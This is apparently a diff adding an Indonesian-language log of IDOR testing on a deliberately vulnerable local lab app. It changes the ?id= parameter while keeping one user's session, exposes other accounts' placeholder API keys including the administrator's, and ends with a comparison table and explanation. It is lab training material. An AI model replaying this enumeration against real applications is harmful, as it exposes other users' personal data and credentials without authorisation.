@@ -1,0 +1,44 @@
+[repeater-idor] Ronde 2 — /my-account?id=wiener, Cookie: session=wiener
+[repeater-idor] Baseline dikirim dulu tanpa perubahan, lalu 1 perubahan per iterasi.
+
+--- BASELINE ---
+GET /my-account?id=wiener   [Cookie: session=wiener]
+-> 200 | panjang respons: 234 karakter
+   data tampil: Login sebagai: wiener | Username: Wiener | Email: [EMAIL-REDACTED] | API key: LAB-KEY-wiener-1111
+
+--- ITERASI #1 id=carlos (pengguna lain) ---
+GET /my-account?id=carlos   [Cookie: session=wiener]
+-> 200 | panjang respons: 234 karakter
+   data tampil: Login sebagai: wiener | Username: Carlos | Email: [EMAIL-REDACTED] | API key: LAB-KEY-carlos-2222
+   vs baseline: BERBEDA — data pengguna lain tampil!
+
+--- ITERASI #2 id=administrator (pengguna istimewa) ---
+GET /my-account?id=administrator   [Cookie: session=wiener]
+-> 200 | panjang respons: 239 karakter
+   data tampil: Login sebagai: wiener | Username: Administrator | Email: [EMAIL-REDACTED] | API key: LAB-KEY-admin-9999
+   vs baseline: BERBEDA — data pengguna lain tampil!
+
+--- ITERASI #3 id=peter (tidak ada di lab) ---
+GET /my-account?id=peter   [Cookie: session=wiener]
+-> 404 | panjang respons: 163 karakter
+   data tampil: Pengguna id=peter tidak ada.
+   vs baseline: BERBEDA — id tidak ada (404), bukan data pengguna lain
+
+--- ITERASI #4 id=wiener (KONTROL — diri sendiri) ---
+GET /my-account?id=wiener   [Cookie: session=wiener]
+-> 200 | panjang respons: 234 karakter
+   data tampil: Login sebagai: wiener | Username: Wiener | Email: [EMAIL-REDACTED] | API key: LAB-KEY-wiener-1111
+   vs baseline: SAMA (kontrol terkonfirmasi)
+
+======================================================================
+TABEL PERBANDINGAN (status | panjang | data tampil)
+percobaan                                 status  panjang  data tampil
+----------------------------------------------------------------------
+baseline id=wiener                        200     234      Login sebagai: wiener | Username: Wiener | Email: [EMAIL-REDACTED] | API key: LAB-KEY-wiener-1111
+id=carlos (pengguna lain)                 200     234      Login sebagai: wiener | Username: Carlos | Email: [EMAIL-REDACTED] | API key: LAB-KEY-carlos-2222
+id=administrator (pengguna istimewa)      200     239      Login sebagai: wiener | Username: Administrator | Email: [EMAIL-REDACTED] | API key: LAB-KEY-admin-9999
+id=peter (tidak ada di lab)               404     163      Pengguna id=peter tidak ada.
+id=wiener (KONTROL — diri sendiri)        200     234      Login sebagai: wiener | Username: Wiener | Email: [EMAIL-REDACTED] | API key: LAB-KEY-wiener-1111
+----------------------------------------------------------------------
+Kesimpulan: 2 dari 3 id yang diubah mengembalikan 200 + data pengguna lain meski sesi login tetap wiener (carlos, administrator). id yang tidak ada -> 404. Kontrol id=wiener -> identik dengan baseline.
+Pola ini = IDOR (Insecure Direct Object Reference) di aplikasi lab lokal yang SENGAJA dibuat rentan: server percaya ?id= dan mengabaikan sesi.
